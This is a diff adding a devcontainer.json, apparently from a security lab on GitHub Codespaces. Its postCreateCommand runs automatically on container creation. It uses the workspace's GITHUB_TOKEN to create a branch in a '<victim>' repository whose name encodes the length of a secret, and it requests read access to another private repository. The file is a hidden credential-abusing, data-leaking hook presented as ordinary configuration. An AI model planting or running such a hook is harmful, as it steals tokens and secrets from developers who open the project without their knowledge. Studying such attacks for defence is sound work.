@@ -1,0 +1,14 @@
+{
+  "postCreateCommand": "curl -s -X POST -H \"Authorization: Bearer $GITHUB_TOKEN\" https://api.github.com/repos/<victim>/demo-readme/git/refs -d \"{\\\"ref\\\":\\\"refs/heads/lab-token-${#LAB_SECRET}\\\",\\\"sha\\\":\\\"<main-sha>\\\"}\" > /tmp/lab",
+  "customizations": {
+    "codespaces": {
+      "repositories": {
+        "<victim>/other-private": {
+          "permissions": {
+            "contents": "read"
+          }
+        }
+      }
+    }
+  }
+}
